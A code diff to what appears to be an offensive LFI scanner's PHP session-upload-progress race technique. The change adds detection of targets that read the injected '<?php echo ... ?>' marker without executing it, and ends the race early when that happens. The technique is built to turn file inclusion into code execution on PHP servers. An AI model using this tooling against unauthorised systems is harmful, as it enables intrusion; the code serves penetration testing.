@@ -92,6 +92,8 @@ class SessionUploadTechnique(BaseTechnique):
                 param_name, s_dir, cleanup_on, progress_name)
             if result == 'Q':
                 return 'Q'
+            if result == 'READ_ONLY':
+                return None
             if isinstance(result, Finding):
                 return result
 
@@ -186,6 +188,7 @@ class SessionUploadTechnique(BaseTechnique):
         )
 
         max_attempts = self.config.race_count
+        read_only_flag = threading.Event()
 
         for attempt in range(1, max_attempts + 1):
             if attempt % 50 == 0:
@@ -196,7 +199,8 @@ class SessionUploadTechnique(BaseTechnique):
             result = self._session_race_attempt(
                 target, upload_headers.encode(),
                 upload_body_bytes, session_file, parts, idx,
-                http_method, param_name, marker, extra)
+                http_method, param_name, marker, extra,
+                read_only_flag=read_only_flag)
             if result == 'Q':
                 return 'Q'
             if isinstance(result, Finding):
@@ -207,6 +211,12 @@ class SessionUploadTechnique(BaseTechnique):
                     f"via session file inclusion! "
                     f"(won on attempt {attempt})", bold=True)
                 return result
+            if read_only_flag.is_set():
+                self.logger.info(
+                    f"session upload progress: target reads file "
+                    f"content but does not execute PHP code "
+                    f"(file_get_contents, not include)")
+                return 'READ_ONLY'
 
         self.logger.info(
             f"session upload progress: failed to win the race "
@@ -267,6 +277,13 @@ class SessionUploadTechnique(BaseTechnique):
         if resp == 'Q':
             return 'Q'
         if resp and resp != '' and marker in resp.body:
+            php_tag = f'<?php echo "{marker}"; ?>'
+            if php_tag in resp.body:
+                self.logger.info(
+                    f"{http_method} parameter '{param_name}' — "
+                    f"session data is readable but NOT executed "
+                    f"(file_get_contents, not include)")
+                return 'READ_ONLY'
             self.logger.info(
                 f"{http_method} parameter '{param_name}' is "
                 f"vulnerable to session upload progress "
@@ -285,7 +302,8 @@ class SessionUploadTechnique(BaseTechnique):
     def _session_race_attempt(self, target, header_bytes,
                                body_bytes, session_file, parts,
                                idx, http_method, param_name,
-                               marker, extra=None):
+                               marker, extra=None,
+                               read_only_flag=None):
         upload_started = threading.Event()
         upload_done = threading.Event()
 
@@ -323,7 +341,8 @@ class SessionUploadTechnique(BaseTechnique):
         try:
             result = self._parallel_lfi(
                 session_file, parts, idx, http_method,
-                param_name, marker, extra=extra)
+                param_name, marker, extra=extra,
+                read_only_flag=read_only_flag)
         except KeyboardInterrupt:
             result = 'Q'
 
@@ -331,7 +350,8 @@ class SessionUploadTechnique(BaseTechnique):
         return result
 
     def _parallel_lfi(self, payload, parts, idx, http_method,
-                      param_name, marker, extra=None):
+                      param_name, marker, extra=None,
+                      read_only_flag=None):
         found = threading.Event()
         result_holder = [None]
         quit_flag = threading.Event()
@@ -346,6 +366,11 @@ class SessionUploadTechnique(BaseTechnique):
                     quit_flag.set()
                     return
                 if resp and resp != '' and marker in resp.body:
+                    php_tag = f'<?php echo "{marker}"; ?>'
+                    if php_tag in resp.body:
+                        if read_only_flag is not None:
+                            read_only_flag.set()
+                        return
                     result_holder[0] = Finding(
                         http_method=http_method,
                         param_name=param_name,
